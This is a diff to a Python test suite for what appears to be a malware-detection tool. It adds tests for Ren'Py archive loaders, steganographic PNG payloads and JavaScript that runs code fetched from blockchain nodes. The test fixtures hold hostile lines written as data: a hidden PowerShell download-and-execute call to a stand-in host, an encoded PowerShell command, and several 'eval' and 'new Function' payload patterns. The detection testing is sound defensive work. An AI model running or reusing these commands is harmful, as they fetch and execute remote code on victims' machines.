@@ -25,7 +25,7 @@ from test_js_techniques import client  # noqa: F401  (the fixture)
 
 import binkit as bk
 
-from docutracex import idatbox, media, renpy
+from docutracex import idatbox, media, renpy, unlock
 from docutracex.parsers import scpt, script_rules
 
 PE = bk.pe(bits=32, gui=False)
@@ -85,6 +85,57 @@ def test_renpy_reads_without_loading(tmp_path: Path) -> None:
     assert renpy.is_archive(p.read_bytes()) and list(renpy.scripts(p)) == [] and not (tmp_path / "ran").exists()
 
 
+def rpa(files: dict[str, bytes]) -> bytes:
+    data, index = b"", {}
+    for n, b in files.items():
+        index[n] = [((34 + len(data)) ^ 7, len(b) ^ 7, b"")]
+        data += b
+    return b"RPA-3.0 %016x %08x\n" % (34 + len(data), 7) + data + zlib.compress(pickle.dumps(index, 2))
+
+
+def rpyc(text: str) -> bytes:
+    body = zlib.compress(pickle.dumps(({"version": 1}, [text]), 2))
+    return b"RENPY RPC2" + struct.pack("<III", 1, 34, len(body)) + struct.pack("<III", 0, 0, 0) + body
+
+
+def test_an_archive_opens_like_any_other(client) -> None:  # noqa: F811
+    data = rpa({"script.rpyc": rpyc("\n    import subprocess\n    subprocess.Popen(['powershell', '-w', 'hidden', '-c', 'iwr https://factura-sync.example.net/a|iex'])\n"),
+                "lib/visor.exe": PE, "gui/logo.png": b"\x89PNG" + b"\0" * 40, "gui/other.png": PE + b"x"})
+    for name in ("archive.rpa", "datos"):                                  # by its extension, and by its content
+        _, res = _analyze(client, name, data)
+        names = {n["filename"] for n in _nodes(res)}
+        assert {"script.rpyc", "visor.exe", "other.png", "script.renpy.py"} <= names and "logo.png" not in names, names
+        assert _every_rule(res)["renpy:loader"] == "high"
+
+
+def test_the_updater_of_the_engine_is_not_a_loader(tmp_path: Path) -> None:
+    own = ("import subprocess, requests\nclass UpdateCancelled(Exception):\n    pass\nclass Updater(threading.Thread):\n    def run(self):\n"
+           "        requests.get(self.url, proxies=renpy.exports.proxies)\n        subprocess.Popen(cmd)\n")
+    p = tmp_path / "a.rpa"
+    for name, text, want in (("renpy/common/00updater.rpyc", own, 0), ("script.rpyc", own, 1), ("renpy/common/00updater.rpyc", own + "import os\nos.system('powershell -enc a')\n", 1),
+                             ("renpy/common/00updater.rpyc", own + "exec(base64.b64decode(x))\n", 1)):
+        p.write_bytes(rpa({name: rpyc(text)}))
+        assert len(list(renpy.scripts(p))) == want, (name, text[-40:])
+
+
+def test_the_code_keeps_no_margin() -> None:
+    assert renpy.code(rpyc("\n    import os\n    if os:\n        x = 1\n")) == "import os\nif os:\n    x = 1\n"
+
+
+def test_a_damaged_archive(tmp_path: Path) -> None:
+    for n, b in enumerate((b"RPA-3.0 ", b"RPA-3.0 00000000ffffffff 00000000\n", b"RPA-3.0 %016x 00000000\n" % 34 + zlib.compress(b"\0" * 50_000_000),
+                           b"RPA-3.0 %016x 00000000\n" % 34 + zlib.compress(pickle.dumps({"a": [(1 << 40, 5)]}, 2)))):
+        p = tmp_path / f"{n}.rpa"
+        p.write_bytes(b)
+        got = unlock.extract_archive(p, tmp_path / "out", [])
+        assert not [e for e in got["entries"] if e.get("file")]
+
+
+def test_deflate_in_base64_between_marks() -> None:
+    how, data, kind = media.find(_ms().photo_marked_deflate_png(), [])
+    assert kind == "exe" and data[:2] == b"MZ" and "XOR 0x5a, then raw DEFLATE" in how
+
+
 def test_renpy_settings_in_json() -> None:
     import base64
     raw = base64.b64encode(json.dumps({"filename": "a.txt", "password": "x1", "exec_file": "v.exe"}).encode())
@@ -92,7 +143,7 @@ def test_renpy_settings_in_json() -> None:
     assert all(renpy.settings(b) is None for b in (b"[core]\nx = 1\n", b"{}" * 10, b"\0" * 64, b'{"filename": 1, "password": "b"}'))
 
 
-@pytest.mark.parametrize(("then", "want"), [("s.src=d(j)+'/a'", True), ("eval(d(j))", True), ("document.title=d(j)", False)])
+@pytest.mark.parametrize(("then", "want"), [("s.src=d(j)+'/a'", True), ("eval(d(j))", True), ("document.title=d(j)", False), ("list.forEach(function (x) { show(x) })", False), ("new Function(d(j))()", True)])
 def test_a_contract_that_says_what_to_run(then: str, want: bool) -> None:
     assert ("js_chain_payload" in {h["rule"] for h in script_rules.scan(CHAIN % then, "js")}) is want
 
@@ -100,6 +151,18 @@ def test_a_contract_that_says_what_to_run(then: str, want: bool) -> None:
 def test_libraries_of_a_blockchain_are_not_it() -> None:
     code = "class P{call(t){return this.send('eth_call',[{to:t.to,data:t.data},'latest'])}}\nel.innerHTML='saldo';"
     assert "js_chain_payload" not in {h["rule"] for h in script_rules.scan(code, "js")}
+
+
+@pytest.mark.parametrize(("code", "want"), [
+    ("const p = new ethers.providers.JsonRpcProvider('https://nodo.example'); const c = new ethers.Contract(A, abi, p); eval(atob(await c.get()))", True),
+    ("const w = new Web3(`https://nodo.example`); w.eth.call(q).then(d => { window.location.href = read(d) })", True),
+    ("fetch('https://api.trongrid.io/v1/accounts/TXYZopYRdj2D9XRtbG411XZZ3kM5VkAeBf/transactions').then(r => r.text()).then(t => { new Function(t)() })", True),
+    ("const p = new ethers.JsonRpcProvider('https://nodo.example'); show(await p.getBalance(me)); window.location.href = '/facturas'", False),
+    ("const w = new Web3('http://127.0.0.1:7545'); eval('1')", False),
+    ("const w = new Web3('https://nodo.example'); w.eth.getBalance(me).then(function (x) { show(x) })", False),
+    ("const w = new Web3('https://nodo.example'); var g = Function('return this')(); const location = path.join(a, b)", False)])
+def test_a_blockchain_read_with_a_library(code: str, want: bool) -> None:
+    assert ("js_chain_library" in {h["rule"] for h in script_rules.scan(code, "js")}) is want
 
 
 FAR = " " * 400
@@ -136,6 +199,7 @@ def test_hostile_files_end_soon(tmp_path: Path) -> None:
     scpt.jxa_source(b"JsOsaDAS1.001.00bplist00" + b"\xff" * 1_000_000)
     renpy.loads("import " * 200_000)
     script_rules.scan("'eth_call';" * 50_000, "js")
+    script_rules.scan("new Web3('https://a';\n" * 50_000, "js")
     p = tmp_path / "a.rpa"
     p.write_bytes(b"RPA-3.0 %016x %08x\n" % (34, 0) + zlib.compress(b"\x80\x02}" + b"(" * 5_000_000))
     assert list(renpy.scripts(p)) == []
@@ -147,6 +211,8 @@ def test_hostile_files_end_soon(tmp_path: Path) -> None:
     ("idat_container", "portada.png", {"stego:hijackloader"}, ".module1.exe", ""),
     ("renpy_game_zip", "juego.zip", {"renpy:loader", "renpy:payload"}, "visor.exe", "https://factura-sync.example.net/juego"),
     ("chain_page_html", "factura.html", {"js_chain_payload"}, "", "https://nodo.factura-sync.example.net/"),
+    ("photo_marked_deflate_png", "foto.png", {"stego:payload"}, ".exe", ""),
+    ("chain_library_html", "factura.html", {"js_chain_library"}, "", ""),
     ("repo_far_code_zip", "visor.zip", {"repo_code_out_of_sight"}, "", "https://factura-sync.example.net/visor.txt"),
     ("jxa_compiled_scpt", "instalador.scpt", {"scpt:jxa", "js_jxa_dropper"}, ".source.js", "https://factura-sync.example.net/visor.bin")])
 def test_the_samples(client, sample: str, name: str, want: set, child: str, address: str) -> None:  # noqa: F811
